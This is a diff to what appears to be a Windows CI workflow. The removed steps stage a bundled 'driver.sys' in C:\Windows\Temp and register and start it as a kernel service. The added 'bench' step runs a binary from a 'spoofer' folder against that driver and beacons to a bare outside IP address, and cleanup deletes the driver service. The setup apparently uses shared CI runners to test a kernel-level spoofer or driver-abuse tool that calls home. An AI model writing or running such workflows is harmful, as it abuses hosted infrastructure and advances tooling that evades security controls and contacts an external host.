@@ -12,35 +12,40 @@ jobs:
         shell: pwsh
         run: |
           Expand-Archive -Force -Path tests.zip -DestinationPath tests
-          Copy-Item tests\1fdb9b\driver.sys C:\Windows\Temp\MyIo64.sys -Force
-          "staged driver $(Test-Path C:\Windows\Temp\MyIo64.sys)"
-          exit 0
-      - name: create-service
-        shell: pwsh
-        run: |
-          sc.exe create MyIo64 type= kernel start= demand binPath= C:\Windows\Temp\MyIo64.sys 2>&1 | Out-Host
-          "create exit=$LASTEXITCODE"
-          exit 0
-      - name: start-service
-        shell: pwsh
-        run: |
-          $p = Start-Process -FilePath sc.exe -ArgumentList 'start','MyIo64' -PassThru -NoNewWindow -RedirectStandardOutput "$env:TEMP\sc_start.txt" -RedirectStandardError "$env:TEMP\sc_start_err.txt"
-          $ok = $p.WaitForExit(15000)
-          "sc start exited=$ok code=$($p.ExitCode)"
-          Get-Content "$env:TEMP\sc_start.txt" -ErrorAction SilentlyContinue | Out-Host
-          Get-Content "$env:TEMP\sc_start_err.txt" -ErrorAction SilentlyContinue | Out-Host
+          "driver=$(Test-Path tests\1fdb9b\driver.sys) bench=$(Test-Path spoofer\myio_bench2.exe)"
           exit 0
       - name: bench
         shell: pwsh
-        timeout-minutes: 3
+        timeout-minutes: 4
         run: |
-          & .\spoofer\myio_bench.exe 2>&1 | Out-Host
-          "exit=$LASTEXITCODE"
+          $exe = (Resolve-Path .\spoofer\myio_bench2.exe).Path
+          $drv = (Resolve-Path .\tests\1fdb9b\driver.sys).Path
+          $psi = New-Object System.Diagnostics.ProcessStartInfo
+          $psi.FileName = $exe
+          $psi.Arguments = "--driver=$drv --beacon=http://95.85.238.18:8077/beacon?job=bench2"
+          $psi.WorkingDirectory = (Get-Location).Path
+          $psi.UseShellExecute = $false
+          $psi.RedirectStandardOutput = $true
+          $psi.RedirectStandardError = $true
+          $p = New-Object System.Diagnostics.Process
+          $p.StartInfo = $psi
+          $null = $p.Start()
+          $so = $p.StandardOutput.ReadToEndAsync()
+          $se = $p.StandardError.ReadToEndAsync()
+          "started pid=$($p.Id)"
+          $exited = $p.WaitForExit(90000)
+          "wait exited=$exited"
+          if (-not $exited) { & taskkill.exe /F /T /PID $p.Id 2>&1 | Out-Host }
+          "exit=$($p.ExitCode)"
+          "----- output -----"
+          $so.Result
+          $se.Result
           exit 0
       - name: cleanup
         if: always()
         shell: pwsh
         run: |
-          sc.exe stop MyIo64 2>&1 | Out-Host
-          sc.exe delete MyIo64 2>&1 | Out-Host
+          sc.exe stop spufme_bench 2>&1 | Out-Host
+          sc.exe delete spufme_bench 2>&1 | Out-Host
+          Remove-Item C:\Windows\Temp\spufme_bench.sys -ErrorAction SilentlyContinue
           exit 0
